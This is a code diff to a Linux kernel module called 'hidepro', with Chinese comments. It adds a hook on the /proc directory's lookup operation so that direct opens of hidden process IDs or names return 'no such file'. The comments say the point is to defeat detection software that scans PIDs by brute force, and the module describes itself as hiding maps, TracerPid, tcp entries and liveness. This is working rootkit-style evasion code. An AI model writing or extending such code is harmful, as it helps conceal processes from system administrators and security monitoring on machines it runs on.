@@ -1298,13 +1298,89 @@ static int hidepro_init(void)
 	proc_fops_own->iterate_shared = my_iterate_shared;
 	proc_inode_bak->i_fop = proc_fops_own;
 
+	/* 第二层：名字解析。只改枚举的话 open("/proc/<pid>") 照样能开 */
+	if (hidepro_lookup_init(proc_inode_bak)) {
+		if (log_hits) pr_info(DRV ": lookup hook skipped\n");
+	}
+
 	p_path_put(&p);
 	if (log_hits) pr_info(DRV ": /proc iterate_shared replaced (fops_bak=%px)\n", proc_fops_bak);
 	return 0;
 }
 
+/* ---------- 10c. /proc/<pid> 直接访问拦截 ---------- */
+/*
+ * 只改 readdir 不够：ls /proc 看不到，但 open("/proc/12345") 照样能开。
+ * 检测软件暴力扫 pid 时就靠这个发现。
+ *
+ * /proc 顶层 inode 的 i_op->lookup 负责"给定名字找 inode"。
+ * 换掉它，命中隐藏规则直接返回 -ENOENT —— 与"目录不存在"不可区分。
+ * 同样是换指针，不碰机器码。
+ */
+static const struct inode_operations *proc_iops_bak;
+static struct inode_operations *proc_iops_own;
+
+static struct dentry *my_lookup(struct inode *dir, struct dentry *dentry,
+				unsigned int flags)
+{
+	const char *nm;
+	size_t len, i;
+	pid_t p = 0;
+
+	if (on_hide_proc && dentry && dentry->d_name.name) {
+		nm = dentry->d_name.name;
+		len = dentry->d_name.len;
+		if (len > 0 && len <= 10) {
+			for (i = 0; i < len; i++) {
+				if (nm[i] < '0' || nm[i] > '9')
+					break;
+				p = p * 10 + (nm[i] - '0');
+			}
+			if (i == len && pid_in_table(p))
+				return ERR_PTR(-ENOENT);
+		}
+		if (name_is_hidden(nm, len))
+			return ERR_PTR(-ENOENT);
+	}
+	return proc_iops_bak->lookup(dir, dentry, flags);
+}
+
+static int hidepro_lookup_init(struct inode *pi)
+{
+	if (!pi || !pi->i_op || !pi->i_op->lookup)
+		return -EINVAL;
+
+	proc_iops_bak = pi->i_op;
+	proc_iops_own = kzalloc(sizeof(*proc_iops_own), GFP_KERNEL);
+	if (!proc_iops_own)
+		return -ENOMEM;
+
+	*proc_iops_own = *proc_iops_bak;
+	proc_iops_own->lookup = my_lookup;
+	pi->i_op = proc_iops_own;
+	if (log_hits) pr_info(DRV ": /proc i_op->lookup replaced\n");
+	return 0;
+}
+
+static void hidepro_lookup_exit(struct inode *pi)
+{
+	if (!pi || !proc_iops_own)
+		return;
+	if (pi->i_op == proc_iops_own) {
+		pi->i_op = proc_iops_bak;
+		kfree(proc_iops_own);
+	} else if (log_hits) {
+		pr_info(DRV ": /proc i_op taken over, own leaked on purpose\n");
+	}
+	proc_iops_own = NULL;
+	proc_iops_bak = NULL;
+}
+
 static void hidepro_exit(void)
 {
+	if (proc_inode_bak)
+		hidepro_lookup_exit(proc_inode_bak);
+
 	if (proc_inode_bak && proc_fops_bak) {
 		/* 只有当前还挂着我们那份才还原。
 		 *
@@ -1707,4 +1783,4 @@ MODULE_LICENSE("GPL");
 
 MODULE_AUTHOR("local");
 MODULE_DESCRIPTION("runtime hide: maps/smaps/comm/TracerPid/tcp/tcp6/liveness");
-MODULE_VERSION("4.3");
+MODULE_VERSION("4.4");
